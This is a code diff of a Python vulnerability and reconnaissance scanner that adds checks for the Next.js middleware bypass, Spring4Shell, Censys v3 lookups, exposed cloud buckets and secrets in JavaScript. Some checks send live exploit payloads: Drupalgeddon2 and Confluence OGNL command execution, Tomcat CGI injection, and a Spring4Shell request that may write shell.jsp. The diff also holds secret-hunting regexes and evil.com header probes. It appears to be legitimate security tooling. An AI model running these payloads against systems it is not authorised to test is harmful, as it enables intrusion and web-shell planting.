-    # CVE-2021-44228 — Log4Shell detection (via header injection)
-    # Just check if the server is vulnerable by looking for Java/Spring indicators first
-    r, base = probe("/")
-    if r and matches(r.headers.get("server","") + r.headers.get("x-powered-by",""),
-                     "java", "spring", "tomcat", "jetty", "wildfly", "jboss"):
-        findings.append({
-            "name":        "Log4j / Java Server Detected (CVE-2021-44228 Risk)",
-            "severity":    "high",
-            "path":        "/",
-            "url":         f"{base}/",
-            "description": "Java-based server detected — verify Log4Shell (CVE-2021-44228) is patched. Server header: " + r.headers.get("server","") + " " + r.headers.get("x-powered-by",""),
-            "status":      r.status_code,
-            "source":      "exploit_template",
-            "cve":         "CVE-2021-44228",
-        })
-
-    # CVE-2019-11043 — PHP-FPM RCE (Nginx + PHP-FPM)
-    r, base = probe("/index.php%0a")
-    if r and r.status_code == 200 and matches(r.headers.get("content-type",""), "php"):
-        add("PHP-FPM Nginx RCE (CVE-2019-11043)", "critical",
-            "/index.php%0a",
-            "PHP-FPM Nginx path info bug may allow RCE",
-            cve="CVE-2019-11043", base=base)
-
-    # CVE-2018-7600 — Drupal RCE "Drupalgeddon2"
-    r, base = probe("/user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax",
-                    method="POST",
-                    data={"form_id": "user_register_form", "_drupal_ajax": "1",
-                          "mail[#post_render][]": "exec", "mail[#type]": "markup",
-                          "mail[#markup]": "echo PWNED"})
-    if r and r.status_code in (200, 500) and matches(r.text, "PWNED", "drupalgeddon"):
-        add("Drupalgeddon2 RCE (CVE-2018-7600)", "critical",
-            "/user/register",
-            "Drupal 6/7/8 remote code execution via form API",
-            cve="CVE-2018-7600", base=base)
-
-    # CVE-2020-14882 — Oracle WebLogic Unauth RCE
-    r, base = probe("/console/images/%252E%252E%252Fconsole.portal")
-    if r and r.status_code == 200 and matches(r.text, "WebLogic", "Oracle"):
-        add("Oracle WebLogic Console Bypass (CVE-2020-14882)", "critical",
-            "/console/images/%252E%252E%252Fconsole.portal",
-            "Oracle WebLogic Server unauthenticated admin console access",
-            cve="CVE-2020-14882", base=base)
-
-    # CVE-2022-26134 — Confluence OGNL RCE
-    r, base = probe("/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/")
-    if r and r.status_code in (200, 400) and matches(r.text, "Confluence", "Atlassian"):
-        add("Confluence OGNL RCE (CVE-2022-26134)", "critical",
-            "/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/",
-            "Atlassian Confluence OGNL injection RCE",
-            cve="CVE-2022-26134", base=base)
-
-    # CVE-2021-26084 — Confluence Server OGNL injection
-    r, base = probe("/pages/doenterpagevariables.action")
-    if r and r.status_code in (200, 302) and matches(r.text, "confluence", "atlassian"):
-        add("Confluence Server Exposed (CVE-2021-26084 Risk)", "high",
-            "/pages/doenterpagevariables.action",
-            "Confluence Server detected — check for CVE-2021-26084 OGNL injection",
-            cve="CVE-2021-26084", base=base)
-
-    # CVE-2019-0232 — Apache Tomcat CGI enableCmdLineArguments RCE
-    r, base = probe("/cgi-bin/test.bat?&dir")
-    if r and r.status_code == 200 and matches(r.text, "Directory of", "Volume in drive"):
-        add("Tomcat CGI RCE (CVE-2019-0232)", "critical",
-            "/cgi-bin/test.bat?&dir",
-            "Apache Tomcat CGI enableCmdLineArguments RCE",
-            cve="CVE-2019-0232", base=base)
-
-    # ═══════════════════════════════════════════════════════
-    # 4. DEFAULT CREDENTIALS / ADMIN PANEL DETECTION
-    # ═══════════════════════════════════════════════════════
-
-    # Jenkins anonymous access
-    r, base = probe("/jenkins/api/json")
-    if r and r.status_code == 200 and matches(r.text, "_class", "jenkins"):
-        add("Jenkins Unauthenticated API Access", "critical", "/jenkins/api/json",
-            "Jenkins API accessible without authentication — full system compromise risk")
-
-    r, base = probe("/api/json")
-    if r and r.status_code == 200 and matches(r.text, "Jenkins", "hudson"):
-        add("Jenkins Root API Anonymous Access", "critical", "/api/json",
-            "Jenkins root API accessible without auth")
-
-    # Grafana anonymous access + version
-    r, base = probe("/api/health")
-    if r and r.status_code == 200:
+    ua = {"User-Agent": DEFAULT_UA}
+    for path in _NEXT_MW_PATHS:
         try:
-            j = r.json()
-            if "grafana" in str(j).lower() or "database" in j:
-                ver = j.get("version", "unknown")
-                add(f"Grafana API Accessible (v{ver})", "high", "/api/health",
-                    f"Grafana health endpoint accessible — version {ver}")
+            a = requests.get(base + path, headers=ua, timeout=7, verify=False, allow_redirects=False)
         except Exception:
-            pass
+            continue
+        if a.status_code not in (301, 302, 303, 307, 308, 401, 403):
+            continue
+        for hv in _NEXT_MW_HEADERS:
+            try:
+                b = requests.get(base + path, headers={**ua, "x-middleware-subrequest": hv},
+                                 timeout=7, verify=False, allow_redirects=False)
+            except Exception:
+                continue
+            if b.status_code != 200 or not b.content:
+                continue
+            try:
+                b2 = requests.get(base + path, headers={**ua, "x-middleware-subrequest": hv},
+                                  timeout=7, verify=False, allow_redirects=False)
+                a2 = requests.get(base + path, headers=ua, timeout=7, verify=False, allow_redirects=False)
+            except Exception:
+                continue
+            if b2.status_code == 200 and a2.status_code == a.status_code:
+                return {"path": path, "url": base + path, "header": hv, "before": a.status_code,
+                        "after": 200, "size": len(b.content)}
+    return None
 
-    # Kibana
-    r, base = probe("/app/kibana")
-    if r and r.status_code == 200 and matches(r.text, "kibana", "elastic"):
-        add("Kibana Dashboard Exposed", "high", "/app/kibana",
-            "Kibana is accessible — may expose Elasticsearch data")
 
-    # Elasticsearch cluster info
-    r, base = probe(":9200/", schemes=[f"http://{domain}"]) or probe("/")
-    if r and r.status_code == 200:
+_NUCLEI_CODE_CHECKS = ("nextjs-middleware-bypass", "spring4shell", "nemesiis", "iis2bleed")
+
+
+def _nuclei_code_checks(domain, base_sigs=None):
+    """
+    The checks that are not single-request rules.
+
+    Next.js middleware bypass (CVE-2025-29927): needs the guarded answer, the
+    bypassed answer and a repeat of both. Spring4Shell (CVE-2022-22965): one
+    request, then a second one for the file it would have written.
+    """
+    if not HAS_REQUESTS:
+        return []
+    H = {"User-Agent": DEFAULT_UA, "Accept": "*/*"}
+    findings = []
+    base, home = None, None
+    for sch in ("https", "http"):
         try:
-            j = r.json()
-            if "cluster_name" in j or "elasticsearch" in str(j).lower():
-                ver = j.get("version", {}).get("number", "unknown")
-                add(f"Elasticsearch Exposed (v{ver})", "critical", "/:9200/",
-                    f"Elasticsearch {ver} cluster accessible without auth — full data exposure")
+            home = requests.get(f"{sch}://{domain}/", headers=H, timeout=6, verify=False, allow_redirects=False)
+            base = f"{sch}://{domain}"
+            break
         except Exception:
-            pass
+            continue
+    if home is None:
+        return findings
 
-    # MongoDB Express
-    r, base = probe("/db/admin/")
-    if r and r.status_code == 200 and matches(r.text, "mongo", "collection", "database"):
-        add("Mongo Express Exposed", "critical", "/db/admin/",
-            "Mongo Express web interface is accessible — full database access")
+    hdr = " ".join(f"{k}: {v}" for k, v in home.headers.items()).lower()
+    if "next.js" in hdr or "x-nextjs" in hdr or "/_next/static" in (home.text or "")[:6000]:
+        res = _nextjs_middleware_bypass(base)
+        if res:
+            findings.append({
+                "name": "Next.js middleware authorization bypass (CVE-2025-29927)", "severity": "critical",
+                "path": res["path"], "url": res["url"], "status": 200, "size": res["size"],
+                "description": (f"{res['path']} answers {res['before']} without credentials, but {res['after']} "
+                                f"with the internal header x-middleware-subrequest: {res['header'][:60]}. "
+                                f"Middleware checks (auth, redirects) can be skipped. Fixed in Next.js 12.3.5, "
+                                f"13.5.9, 14.2.25 and 15.2.3 [CVE-2025-29927]"),
+                "source": "recent_cve", "cve": "CVE-2025-29927", "rule_id": "nextjs-middleware-bypass"})
 
-    # Hadoop YARN RCE
-    r, base = probe("/ws/v1/cluster/info", schemes=[f"http://{domain}"])
-    if r and r.status_code == 200 and matches(r.text, "hadoop", "yarn", "clusterInfo"):
-        add("Hadoop YARN REST API Exposed", "critical", "/ws/v1/cluster/info",
-            "Hadoop YARN ResourceManager API is accessible — potential RCE via app submission")
-
-    # Redis (via HTTP probe on port 6379 — limited check)
-    # Consul API
-    r, base = probe("/v1/agent/self", schemes=[f"http://{domain}"])
-    if r and r.status_code == 200 and matches(r.text, "consul", "Config", "NodeName"):
-        add("Consul Agent API Exposed", "critical", "/v1/agent/self",
-            "HashiCorp Consul agent API is accessible without authentication")
-
-    # ═══════════════════════════════════════════════════════
-    # 5. SSRF + OPEN REDIRECT DETECTION
-    # ═══════════════════════════════════════════════════════
-
-    # (Open-redirect probing removed — it produced false positives on hosts that
-    #  redirect to their own www/apex while echoing the payload in the query
-    #  string, and confirming a real open redirect reliably needs more than a
-    #  substring match on the Location header.)
-
-    # ═══════════════════════════════════════════════════════
-    # 6. MISCONFIGURATION DETECTION
-    # ═══════════════════════════════════════════════════════
-
-    # CORS wildcard misconfiguration
-    r, base = probe("/api/", extra_headers={"Origin": "https://evil.com"})
-    if r:
-        acao = r.headers.get("access-control-allow-origin", "")
-        acac = r.headers.get("access-control-allow-credentials", "")
-        if acao == "*" and "true" in acac.lower():
-            add("CORS Wildcard + Credentials (Critical)", "critical", "/api/",
-                "Access-Control-Allow-Origin: * with Credentials: true — authentication bypass risk")
-        elif acao == "https://evil.com":
-            add("CORS Arbitrary Origin Reflected", "high", "/api/",
-                f"CORS reflects arbitrary Origin: {acao} — potential credential theft")
-
-    # HTTP TRACE method enabled
-    r, base = probe("/", method="GET", extra_headers={"X-Custom-Header": "trace-test"})
     try:
-        trace_r = requests.request("TRACE", f"{base}/", headers=HEADERS,
-                                   timeout=5, verify=False, allow_redirects=False)
-        if trace_r.status_code == 200 and "trace-test" in trace_r.text:
-            add("HTTP TRACE Method Enabled", "medium", "/",
-                "TRACE method enabled — XST (Cross-Site Tracing) attack possible")
+        r = requests.get(base + "/", timeout=6, verify=False, allow_redirects=False,
+                         headers={**H, "suffix": "%>//", "c1": "Runtime", "c2": "<%", "DNT": "1"})
+        if r.status_code in (200, 400, 500):
+            r2 = requests.get(base + "/shell.jsp", headers=H, timeout=6, verify=False, allow_redirects=False)
+            if r2.status_code == 200 and not (base_sigs and _is_catchall(r2, base_sigs, "/shell.jsp")) \
+                    and not _looks_soft_404(r2):
+                findings.append({
+                    "name": "Spring4Shell (CVE-2022-22965)", "severity": "critical", "path": "/shell.jsp",
+                    "url": base + "/shell.jsp", "status": 200, "size": len(r2.content),
+                    "description": "Spring Framework RCE - shell.jsp may have been created [CVE-2022-22965]",
+                    "source": "exploit_template", "cve": "CVE-2022-22965", "rule_id": "spring4shell"})
     except Exception:
         pass
-
-    # Host header injection
-    r, base = probe("/", extra_headers={"Host": "evil.com"})
-    if r and r.status_code == 200:
-        if "evil.com" in r.text:
-            add("Host Header Injection", "high", "/",
-                "Server reflects arbitrary Host header value — password reset poisoning risk")
-
-    # Clickjacking — missing X-Frame-Options
-    r, base = probe("/")
-    if r and r.status_code == 200:
-        xfo = r.headers.get("x-frame-options", "")
-        csp = r.headers.get("content-security-policy", "")
-        if not xfo and "frame-ancestors" not in csp:
-            add("Clickjacking — No X-Frame-Options", "medium", "/",
-                "No X-Frame-Options or CSP frame-ancestors — site can be embedded in iframes")
-
+    try:
+        findings += _iis_december_checks(domain)      # NemesIIS + iis2bleed
+    except Exception:
+        pass
     return findings
-
-
 
 
 # ═══════════════════════════════════════════════════════════════
@@ -8218,6 +9650,56 @@ def scan_shodan(domain):
 # MODULE: CENSYS (free unauthenticated search + deep link)
 # ═══════════════════════════════════════════════════════════════
 
+def _censys_host_v3(host):
+    """Flatten a Censys Platform v3 host resource into Kumo's ip_data shape."""
+    services = []
+    for svc in host.get("services") or []:
+        sw = svc.get("software") or []
+        prod = ""
+        if sw and isinstance(sw[0], dict):
+            prod = " ".join(x for x in (sw[0].get("vendor"), sw[0].get("product"),
+                                        sw[0].get("version")) if x)
+        services.append({
+            "port": svc.get("port"),
+            "transport_protocol": svc.get("transport_protocol", "tcp"),
+            "service_name": svc.get("protocol") or svc.get("service_name", ""),
+            "product": prod,
+        })
+    loc = host.get("location") or {}
+    asn = host.get("autonomous_system") or {}
+    labels = [l.get("value") if isinstance(l, dict) else l for l in (host.get("labels") or [])]
+    return {
+        "services": services,
+        "ports": sorted({s["port"] for s in services if isinstance(s.get("port"), int)}),
+        "os": ((host.get("operating_system") or {}).get("product") or ""),
+        "country": loc.get("country", ""), "city": loc.get("city", ""),
+        "asn": asn.get("asn", ""), "asn_name": asn.get("name", ""),
+        "labels": [l for l in labels if l],
+        "source": "censys_platform_api",
+    }
+
+
+def _censys_find_cert(hit):
+    """Pull a certificate summary out of a v3 search hit, whatever it is wrapped in."""
+    stack = [hit]
+    while stack:
+        cur = stack.pop()
+        if isinstance(cur, dict):
+            parsed = cur.get("parsed")
+            if isinstance(parsed, dict) and ("subject_dn" in parsed or "validity_period" in parsed or "validity" in parsed):
+                val = parsed.get("validity_period") or parsed.get("validity") or {}
+                return {"common_name": parsed.get("subject_dn", ""), "issuer": parsed.get("issuer_dn", ""),
+                        "not_before": str(val.get("not_before") or val.get("start") or "")[:10],
+                        "not_after": str(val.get("not_after") or val.get("end") or "")[:10],
+                        "names": (cur.get("names") or [])[:20],
+                        "fingerprint": (cur.get("fingerprint_sha256") or "")[:16],
+                        "source": "censys_platform_api"}
+            stack.extend(cur.values())
+        elif isinstance(cur, list):
+            stack.extend(cur)
+    return None
+
+
 def scan_censys(domain):
     """
     Censys integration — two tiers:
@@ -8226,24 +9708,31 @@ def scan_censys(domain):
     search page for visible metadata + builds deep-link URLs for
     every interesting query (hosts, certs, domain, ASN, etc.)
 
-    Tier 2 (if CENSYS_API_ID + CENSYS_API_SECRET env vars set):
-    queries the official Censys Search v2 API for full structured
-    data: open ports, services, TLS certs, location, ASN, labels.
+    Tier 2 (if CENSYS_PAT is set, plus CENSYS_ORG_ID for organisation
+    accounts): the Censys Platform API v3 for full structured data: open
+    ports, services, software, location, ASN, labels, and certificates.
+    CENSYS_API_ID + CENSYS_API_SECRET still drive the legacy Search v2 API
+    while Censys keeps it running.
     """
     import os
 
     ips = resolve(domain)
     all_v4 = ips.get("v4", [])
 
+    pat        = os.environ.get("CENSYS_PAT", "").strip() or os.environ.get("CENSYS_API_TOKEN", "").strip()
+    org_id     = os.environ.get("CENSYS_ORG_ID", "").strip()
     api_id     = os.environ.get("CENSYS_API_ID", "").strip()
     api_secret = os.environ.get("CENSYS_API_SECRET", "").strip()
-    has_api    = bool(api_id and api_secret)
+    has_platform = bool(pat)
+    has_legacy   = bool(api_id and api_secret) and not has_platform
+    has_api      = has_platform or has_legacy
 
     d = quote(domain)
     results = {
         "domain": domain,
         "ips": all_v4,
         "api_used": has_api,
+        "api": "platform-v3" if has_platform else ("legacy-v2" if has_legacy else None),
         "links": {},
         "ip_data": {},
         "certificates": [],
@@ -8305,12 +9794,49 @@ def scan_censys(domain):
     except Exception:
         pass
 
-    # ── Full Censys API (optional) ──
-    if has_api:
+    # ── Censys Platform API (optional) ──
+    # Legacy Search (search.censys.io, API ID + secret) was deprecated in
+    # September 2026 and its API is being decommissioned; new accounts only get
+    # Personal Access Tokens. The Platform API takes the PAT as a Bearer token
+    # and the organisation ID as X-Organization-ID.
+    if has_platform:
+        headers = {"Authorization": f"Bearer {pat}",
+                   "Accept": "application/vnd.censys.api.v3.host.v1+json"}
+        if org_id:
+            headers["X-Organization-ID"] = org_id
+        for ip in all_v4[:5]:
+            try:
+                r = requests.get(f"https://api.platform.censys.io/v3/global/asset/host/{ip}",
+                                 headers=headers, timeout=15)
+                if r is None or r.status_code != 200:
+                    if r is not None and r.status_code in (401, 403):
+                        results["api_error"] = f"Censys Platform API refused the token (HTTP {r.status_code})"
+                    continue
+                host = ((r.json() or {}).get("result") or {}).get("resource") or {}
+                results["ip_data"][ip] = _censys_host_v3(host)
+            except Exception:
+                pass
+        try:
+            sh = dict(headers)
+            sh["Accept"] = "application/json"
+            sh["Content-Type"] = "application/json"
+            rr = requests.post("https://api.platform.censys.io/v3/global/search/query",
+                               headers=sh, timeout=20,
+                               data=json.dumps({"query": f'cert.names: "{domain}"', "page_size": 25}))
+            if rr.status_code == 200:
+                for hit in ((rr.json() or {}).get("result") or {}).get("hits", [])[:25]:
+                    cert = _censys_find_cert(hit)
+                    if cert:
+                        results["certificates"].append(cert)
+        except Exception:
+            pass
+    elif has_legacy:
         import base64
         auth = base64.b64encode(f"{api_id}:{api_secret}".encode()).decode()
         headers = {"Authorization": f"Basic {auth}", "Content-Type": "application/json"}
-
+        results["api_note"] = ("Using the legacy Censys Search API (CENSYS_API_ID/SECRET), which "
+                               "Censys is decommissioning. Set CENSYS_PAT (and CENSYS_ORG_ID) to "
+                               "use the Platform API.")
         for ip in all_v4[:5]:
             try:
                 r = req(f"https://search.censys.io/api/v2/hosts/{ip}", headers=headers, timeout=15)
@@ -8329,41 +9855,17 @@ def scan_censys(domain):
                     asn = host.get("autonomous_system", {})
                     results["ip_data"][ip] = {
                         "services": services,
+                        "ports": [s["port"] for s in services if s.get("port")],
                         "os":       host.get("operating_system", {}).get("product", ""),
                         "country":  loc.get("country", ""),
                         "city":     loc.get("city", ""),
                         "asn":      asn.get("asn", ""),
                         "asn_name": asn.get("name", ""),
                         "labels":   host.get("labels", []),
-                        "source":   "censys_api",
+                        "source":   "censys_legacy_api",
                     }
             except Exception:
                 pass
-
-        # Certificate search via API
-        try:
-            payload = json.dumps({"q": domain, "per_page": 25})
-            import urllib.request
-            req2 = urllib.request.Request(
-                "https://search.censys.io/api/v2/certificates/search",
-                data=payload.encode(),
-                headers={"Authorization": f"Basic {auth}", "Content-Type": "application/json"},
-                method="POST"
-            )
-            with urllib.request.urlopen(req2, timeout=15) as resp:
-                cert_data = json.loads(resp.read())
-                for hit in cert_data.get("result", {}).get("hits", [])[:10]:
-                    parsed = hit.get("parsed", {})
-                    results["certificates"].append({
-                        "common_name": parsed.get("subject_dn", ""),
-                        "issuer": parsed.get("issuer_dn", ""),
-                        "not_before": parsed.get("validity", {}).get("start", "")[:10],
-                        "not_after": parsed.get("validity", {}).get("end", "")[:10],
-                        "fingerprint": hit.get("fingerprint_sha256", "")[:16] + "...",
-                        "source": "censys_api",
-                    })
-        except Exception:
-            pass
 
     results["summary"] = {
         "ips_found": len(all_v4),
@@ -8391,11 +9893,17 @@ def scan_wafw00f(domain):
     wafw00f_bin = shutil.which("wafw00f")
 
     if wafw00f_bin:
+        hdr_file = None
         try:
-            result = subprocess.run(
-                [wafw00f_bin, f"https://{domain}", "-a", "-o", "-"],
-                capture_output=True, text=True, timeout=45
-            )
+            cmd = [wafw00f_bin, f"https://{domain}", "-a", "-o", "-"]
+            if http_profile(domain):
+                import tempfile
+                extra = {"User-Agent": profile_user_agent(domain), **profile_headers(domain)}
+                with tempfile.NamedTemporaryFile("w", suffix=".txt", delete=False) as fh:
+                    fh.write("".join(f"{k}: {v}\n" for k, v in extra.items()))
+                    hdr_file = fh.name
+                cmd += ["-H", hdr_file]
+            result = subprocess.run(cmd, capture_output=True, text=True, timeout=45)
             output = result.stdout + result.stderr
             detected = _parse_wafw00f_output(output)
             return {
@@ -8409,6 +9917,12 @@ def scan_wafw00f(domain):
             pass
         except Exception:
             pass
+        finally:
+            if hdr_file:
+                try:
+                    os.unlink(hdr_file)
+                except OSError:
+                    pass
 
     return _wafw00f_python(domain)
 
@@ -9333,7 +10847,7 @@ def scan_breachintel(domain):
         # (0 or unset means no limit), and whatever happens the counts are
         # reported rather than quietly truncated.
         try:
-            _cap = int(os.environ.get("KUMO_MAX_EMAIL_CHECKS", "0") or 0)
+            _cap = _env_int("KUMO_MAX_EMAIL_CHECKS", 0, 0)
         except ValueError:
             _cap = 0
         _all_sorted = sorted(all_stealer_emails)
@@ -9575,7 +11089,7 @@ def _collect_domain_emails(domain):
                     sources_used.append("homepage")
             break
         except Exception:
-            break
+            continue
 
     # ── Source 5: DNS SOA record (often has admin email) ──
     try:
@@ -9827,6 +11341,68 @@ def scan_favicon(domain):
 # ═══════════════════════════════════════════════════════════════════
 # MODULE: CLOUD BUCKET FINDER
 # ═══════════════════════════════════════════════════════════════════
+_BUCKET_REF_PATTERNS = [
+    ("AWS S3", r'([a-z0-9][a-z0-9.\-]{1,61}[a-z0-9])\.s3[.\-](?:[a-z0-9\-]+\.)?amazonaws\.com', None),
+    ("AWS S3", r'(?<![a-z0-9.\-])s3[.\-](?:[a-z0-9\-]+\.)?amazonaws\.com/([a-z0-9][a-z0-9.\-]{1,61}[a-z0-9])(?=[/"\'\s?])', None),
+    ("GCP Storage", r'storage\.googleapis\.com/([a-z0-9][a-z0-9._\-]{1,61}[a-z0-9])(?=[/"\'\s?])', None),
+    ("GCP Storage", r'([a-z0-9][a-z0-9._\-]{1,61}[a-z0-9])\.storage\.googleapis\.com', None),
+    ("Azure Blob", r'([a-z0-9]{3,24})\.blob\.core\.windows\.net/([a-z0-9][a-z0-9\-]{1,61}[a-z0-9])', "azure"),
+    ("DigitalOcean Spaces", r'([a-z0-9][a-z0-9\-]{1,61}[a-z0-9])\.([a-z]{3}\d)\.digitaloceanspaces\.com', "do"),
+]
+
+
+def _site_bucket_refs(domain, max_js=15):
+    """Storage buckets referenced by the homepage and its first-party JS."""
+    if not HAS_REQUESTS:
+        return []
+    texts = []
+    home = None
+    for scheme in ("https", "http"):
+        try:
+            home = requests.get(f"{scheme}://{domain}/", timeout=8, verify=False,
+                                allow_redirects=True, headers={"User-Agent": DEFAULT_UA})
+            break
+        except Exception:
+            continue
+    if home is None or not home.text:
+        return []
+    texts.append(("homepage", home.text[:1_500_000]))
+    js = []
+    for m in re.finditer(r'<script[^>]+src=["\']([^"\'> ]+)["\']', home.text, re.I):
+        u = requests.compat.urljoin(home.url, m.group(1))
+        host = (urlsplit(u).hostname or "").lower()
+        dom = domain.split(":")[0].lower()
+        if host == dom or host.endswith("." + dom):
+            js.append(u)
+
+    def _get(u):
+        try:
+            r = requests.get(u, timeout=8, verify=False, headers={"User-Agent": DEFAULT_UA})
+            return (u.split("/")[-1][:60], r.text[:1_500_000]) if r.status_code == 200 else None
+        except Exception:
+            return None
+    with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+        texts += [t for t in ex.map(_get, js[:max_js]) if t]
+
+    seen, out = set(), []
+    for src, text in texts:
+        for prov, pat, kind in _BUCKET_REF_PATTERNS:
+            for m in re.finditer(pat, text, re.I):
+                if kind == "azure":
+                    name, extra = m.group(2).lower(), m.group(1).lower()
+                elif kind == "do":
+                    name, extra = m.group(1).lower(), m.group(2).lower()
+                else:
+                    name, extra = m.group(1).lower(), None
+                if prov == "AWS S3" and name in ("s3", "www", "aws"):
+                    continue
+                key = (prov, name, extra)
+                if key not in seen:
+                    seen.add(key)
+                    out.append((prov, name, extra, src))
+    return out[:40]
+
+
 def scan_cloud_buckets(domain):
     """
     Finds exposed cloud storage buckets (S3, Azure Blob, GCP, DigitalOcean).
@@ -9956,14 +11532,61 @@ def scan_cloud_buckets(domain):
                 found.append(res)
         return found
 
+    # ── Buckets the site really uses come first. A bucket URL in the page or
+    #    its JS is a real, in-use bucket; guessing names from the domain only
+    #    finds the ones that happen to follow a naming pattern. ──
+    refs = _site_bucket_refs(domain)
+    result["referenced"] = [{"provider": p, "bucket": b, "found_in": src} for p, b, _x, src in refs]
+
+    def probe_ref(ref):
+        prov, name, extra, src = ref
+        hit = None
+        if prov == "AWS S3":
+            hit = check_s3(name)
+        elif prov == "GCP Storage":
+            hit = check_gcp(name)
+        elif prov == "Azure Blob":
+            url = f"https://{extra}.blob.core.windows.net/{name}?restype=container&comp=list"
+            try:
+                r = requests.get(url, timeout=6, verify=False, headers={"User-Agent": DEFAULT_UA})
+                if r.status_code == 200 and "<EnumerationResults" in r.text:
+                    hit = {"bucket": f"{extra}/{name}", "provider": "Azure Blob", "url": url,
+                           "severity": "critical",
+                           "status": f"PUBLIC — container listing enabled ({r.text.count('<Name>')} objects)",
+                           "files_exposed": r.text.count("<Name>"), "sample_files": []}
+            except Exception:
+                pass
+        elif prov == "DigitalOcean Spaces":
+            url = f"https://{name}.{extra}.digitaloceanspaces.com/"
+            try:
+                r = requests.get(url, timeout=6, verify=False, headers={"User-Agent": DEFAULT_UA})
+                if r.status_code == 200 and "<ListBucketResult" in r.text:
+                    hit = {"bucket": name, "provider": "DigitalOcean Spaces", "url": url,
+                           "severity": "critical", "status": "PUBLIC — directory listing enabled",
+                           "files_exposed": r.text.count("<Key>"), "sample_files": []}
+            except Exception:
+                pass
+        if hit:
+            hit["referenced_by_site"] = True
+            hit["found_in"] = src
+        return hit
+
+    ref_hits = []
+    if refs:
+        with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
+            ref_hits = [h for h in ex.map(probe_ref, refs) if h]
+    result["exposed"].extend(ref_hits)
+    done = {(h["provider"], h["bucket"]) for h in ref_hits}
+
     names_list = sorted(bucket_names)
-    result["checked"] = len(names_list) * 3  # 3 providers each
+    result["checked"] = len(names_list) * 3 + len(refs)  # 3 providers each + referenced
 
     with concurrent.futures.ThreadPoolExecutor(max_workers=30) as ex:
         for batch in ex.map(probe_bucket, names_list):
             if batch:
                 with _lock:
-                    result["exposed"].extend(batch)
+                    result["exposed"].extend(b for b in batch
+                                             if (b["provider"], b["bucket"]) not in done)
 
     # Sort: critical first, then by provider
     result["exposed"].sort(
@@ -10068,7 +11691,9 @@ def scan_js_secrets(domain):
         (_re.compile(r'(?i)aws.?session.?token\s*[:=]\s*["\']([A-Za-z0-9/+=]{100,})["\']'),                    "AWS Session Token",       "critical"),
         (_re.compile(r'(?i)aws.?account.?id\s*[:=]\s*["\']?(\d{12})["\']?'),                                   "AWS Account ID",          "high"),
         # ── Google ───────────────────────────────────────────────────
-        (_re.compile(r'AIza[0-9A-Za-z\-_]{35}'),                                                                "Google API Key",          "high"),
+        # Google browser keys (Maps, Firebase web config) are public by design;
+        # only a key that works on a paid API matters, which needs a manual check.
+        (_re.compile(r'AIza[0-9A-Za-z\-_]{35}'),                                                                "Google API Key",          "info"),
         (_re.compile(r'(?i)google.?client.?secret\s*[:=]\s*["\']([^"\']{20,})["\']'),                          "Google Client Secret",    "high"),
         (_re.compile(r'(?i)google.?oauth.?token\s*[:=]\s*["\']([^"\']{20,})["\']'),                            "Google OAuth Token",      "high"),
         (_re.compile(r'ya29\.[0-9A-Za-z\-_]+'),                                                                 "Google OAuth Token",      "high"),
@@ -10093,7 +11718,7 @@ def scan_js_secrets(domain):
         (_re.compile(r'key-[0-9a-zA-Z]{32}'),                                                                   "Mailgun API Key",         "high"),
         (_re.compile(r'(?i)mailchimp.?api.?key\s*[:=]\s*["\']([a-zA-Z0-9\-]{36})["\']'),                      "Mailchimp API Key",       "high"),
         # ── Firebase ─────────────────────────────────────────────────
-        (_re.compile(r'(?i)(firebase.?api.?key|firebase.?key)\s*[:=]\s*["\']([A-Za-z0-9\-_]{30,})["\']'),     "Firebase API Key",        "high"),
+        (_re.compile(r'(?i)(firebase.?api.?key|firebase.?key)\s*[:=]\s*["\']([A-Za-z0-9\-_]{30,})["\']'),     "Firebase API Key",        "info"),
         (_re.compile(r'https://[a-zA-Z0-9\-]+\.firebaseio\.com'),                                               "Firebase Database URL",   "medium"),
         # ── JWT ──────────────────────────────────────────────────────
         (_re.compile(r'eyJ[A-Za-z0-9\-_=]+\.[A-Za-z0-9\-_=]+\.?[A-Za-z0-9\-_=]*'),                           "JWT Token",               "high"),
@@ -10251,10 +11876,45 @@ def scan_js_secrets(domain):
         result["error"] = "Homepage unreachable — nothing to scan"
         return result
 
+    # ── Step 1b: a few more first-party pages. Login and app pages often load
+    #    bundles the marketing homepage never does. ──────────────────────────
+    if html:
+        extra_pages = []
+        for m in _re.finditer(r'href=["\'](/[A-Za-z0-9_\-/]{1,60})["\']', html):
+            pth = m.group(1)
+            if pth != "/" and not _re.search(r'\.(css|png|jpe?g|svg|ico|woff2?|pdf|xml)$', pth, _re.I) \
+                    and pth not in extra_pages:
+                extra_pages.append(pth)
+        prio = [p for p in extra_pages if _re.search(r'login|signin|app|account|dashboard|portal|admin', p, _re.I)]
+        extra_pages = (prio + [p for p in extra_pages if p not in prio])[:5]
+
+        def _page_js(pth):
+            try:
+                pr = requests.get(f"{used_scheme}://{domain}{pth}", timeout=8, verify=False,
+                                  allow_redirects=True, headers=UA)
+            except Exception:
+                return []
+            if pr.status_code != 200 or not pr.text:
+                return []
+            out = []
+            for m2 in _re.finditer(r'<script[^>]+src=["\']([^"\'> ]+)["\']', pr.text, _re.I):
+                raw = m2.group(1).strip()
+                if raw and not any(c in raw.lower() for c in SKIP_CDNS):
+                    u2 = absolutise(raw, used_scheme)
+                    if is_first_party(_up.urlparse(u2).netloc):
+                        out.append(u2)
+            return out
+        if extra_pages:
+            with concurrent.futures.ThreadPoolExecutor(max_workers=5) as ex:
+                for lst in ex.map(_page_js, extra_pages):
+                    js_urls.update(lst)
+            result["sources"]["pages"] = len(extra_pages)
+
     # ── Step 2: fetch the JS files, then follow one level of webpack/Vite
     #    chunk references found inside them (that is where SPA secrets live). ──
     _lock = _thr.Lock()
     fetched = set()
+    map_urls = set()
 
     def fetch_js(u, collect_chunks=False):
         if u in fetched or len(fetched) >= MAX_FILES:
@@ -10270,6 +11930,11 @@ def scan_js_secrets(domain):
         with _lock:
             sources.append((u.split("?")[0][-70:], body))
             result["js_files"].append(u)
+            # A source map holds the original, unminified source (comments,
+            # config, internal URLs). Queue it when the bundle points at one.
+            sm = _re.search(r'//[#@]\s*sourceMappingURL=([^\s\'"]+\.map)\s*$', body[-600:], _re.M)
+            if sm and not sm.group(1).startswith("data:"):
+                map_urls.add(_up.urljoin(u, sm.group(1)))
         if not collect_chunks:
             return []
         # chunk manifests: "static/js/453.9f2a.chunk.js", "/assets/index-ab12.js"
